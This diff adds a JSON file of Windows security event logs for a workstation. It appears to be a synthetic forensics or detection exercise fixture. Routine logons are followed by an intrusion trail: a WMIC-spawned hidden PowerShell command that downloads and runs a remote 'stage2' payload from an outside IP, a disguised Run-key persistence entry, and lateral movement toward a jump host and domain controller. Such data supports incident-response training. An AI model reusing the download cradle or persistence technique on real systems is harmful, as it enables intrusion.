@@ -1,0 +1,154 @@
+[
+  {
+    "TimeCreated": "2026-03-10T13:17:00.000Z",
+    "EventID": 4624,
+    "Computer": "WS03.meridian.local",
+    "Description": "An account was successfully logged on.",
+    "LogonType": 2,
+    "TargetUserName": "dpark",
+    "IpAddress": "-",
+    "LogonProcessName": "User32"
+  },
+  {
+    "TimeCreated": "2026-03-10T16:13:00.000Z",
+    "EventID": 4624,
+    "Computer": "WS03.meridian.local",
+    "Description": "An account was successfully logged on.",
+    "LogonType": 2,
+    "TargetUserName": "dpark",
+    "IpAddress": "-",
+    "LogonProcessName": "User32"
+  },
+  {
+    "TimeCreated": "2026-03-10T21:00:00.000Z",
+    "EventID": 4624,
+    "Computer": "WS03.meridian.local",
+    "Description": "An account was successfully logged on.",
+    "LogonType": 2,
+    "TargetUserName": "dpark",
+    "IpAddress": "-",
+    "LogonProcessName": "User32"
+  },
+  {
+    "TimeCreated": "2026-03-10T21:10:00.000Z",
+    "EventID": 4624,
+    "Computer": "WS03.meridian.local",
+    "Description": "An account was successfully logged on.",
+    "LogonType": 2,
+    "TargetUserName": "dpark",
+    "IpAddress": "-",
+    "LogonProcessName": "User32"
+  },
+  {
+    "TimeCreated": "2026-03-11T06:12:00.000Z",
+    "EventID": 4624,
+    "Computer": "WS03.meridian.local",
+    "Description": "An account was successfully logged on.",
+    "LogonType": 2,
+    "TargetUserName": "dpark",
+    "IpAddress": "-",
+    "LogonProcessName": "User32"
+  },
+  {
+    "TimeCreated": "2026-03-11T17:55:00.000Z",
+    "EventID": 4624,
+    "Computer": "WS03.meridian.local",
+    "Description": "An account was successfully logged on.",
+    "LogonType": 2,
+    "TargetUserName": "dpark",
+    "IpAddress": "-",
+    "LogonProcessName": "User32"
+  },
+  {
+    "TimeCreated": "2026-03-11T21:03:00.000Z",
+    "EventID": 4624,
+    "Computer": "WS03.meridian.local",
+    "Description": "An account was successfully logged on.",
+    "LogonType": 2,
+    "TargetUserName": "dpark",
+    "IpAddress": "-",
+    "LogonProcessName": "User32"
+  },
+  {
+    "TimeCreated": "2026-03-12T07:16:00.000Z",
+    "EventID": 4624,
+    "Computer": "WS03.meridian.local",
+    "Description": "An account was successfully logged on.",
+    "LogonType": 2,
+    "TargetUserName": "dpark",
+    "IpAddress": "-",
+    "LogonProcessName": "User32"
+  },
+  {
+    "TimeCreated": "2026-03-13T03:42:18.000Z",
+    "EventID": 4624,
+    "Computer": "WS03.meridian.local",
+    "Description": "An account was successfully logged on.",
+    "LogonType": 3,
+    "TargetUserName": "mthompson",
+    "IpAddress": "10.10.10.45",
+    "LogonProcessName": "NtLmSsp",
+    "AuthenticationPackageName": "NTLM"
+  },
+  {
+    "TimeCreated": "2026-03-13T03:42:21.000Z",
+    "EventID": 4688,
+    "Computer": "WS03.meridian.local",
+    "Description": "A new process has been created.",
+    "NewProcessName": "C:\\Windows\\System32\\wbem\\WMIC.exe",
+    "ParentProcessName": "C:\\Windows\\System32\\svchost.exe",
+    "SubjectUserName": "mthompson",
+    "CommandLine": "wmic /node:WS03 process call create \"powershell -nop -w hidden -c IEX(New-Object Net.WebClient).DownloadString('https://104.248.89.172/stage2')\""
+  },
+  {
+    "TimeCreated": "2026-03-13T03:42:26.000Z",
+    "EventID": 4688,
+    "Computer": "WS03.meridian.local",
+    "Description": "A new process has been created.",
+    "NewProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentProcessName": "C:\\Windows\\System32\\wbem\\WMIC.exe",
+    "SubjectUserName": "mthompson",
+    "CommandLine": "powershell -nop -w hidden -c IEX(New-Object Net.WebClient).DownloadString('https://104.248.89.172/stage2')"
+  },
+  {
+    "TimeCreated": "2026-03-13T03:45:22.000Z",
+    "EventID": 4657,
+    "Computer": "WS03.meridian.local",
+    "Description": "A registry value was modified.",
+    "SubjectUserName": "mthompson",
+    "ObjectName": "\\REGISTRY\\MACHINE\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
+    "ObjectValueName": "SecurityHealthMonitor",
+    "NewValue": "C:\\ProgramData\\Microsoft\\SecurityHealth\\monitor.exe"
+  },
+  {
+    "TimeCreated": "2026-03-14T01:08:44.000Z",
+    "EventID": 4648,
+    "Computer": "WS03.meridian.local",
+    "Description": "A logon was attempted using explicit credentials.",
+    "SubjectUserName": "mthompson",
+    "TargetUserName": "mthompson",
+    "TargetServerName": "jump01.meridian.local",
+    "TargetInfo": "jump01.meridian.local"
+  },
+  {
+    "TimeCreated": "2026-03-14T01:08:46.000Z",
+    "EventID": 5156,
+    "Computer": "WS03.meridian.local",
+    "Description": "The Windows Filtering Platform has permitted a connection.",
+    "Application": "C:\\Windows\\System32\\mstsc.exe",
+    "Direction": "Outbound",
+    "DestAddress": "10.10.40.10",
+    "DestPort": 3389,
+    "Protocol": 6
+  },
+  {
+    "TimeCreated": "2026-03-15T02:33:15.000Z",
+    "EventID": 4648,
+    "Computer": "WS03.meridian.local",
+    "Description": "A logon was attempted using explicit credentials.",
+    "SubjectUserName": "mthompson",
+    "TargetUserName": "Administrator",
+    "TargetServerName": "dc01.meridian.local",
+    "TargetInfo": "dc01.meridian.local"
+  }
+]
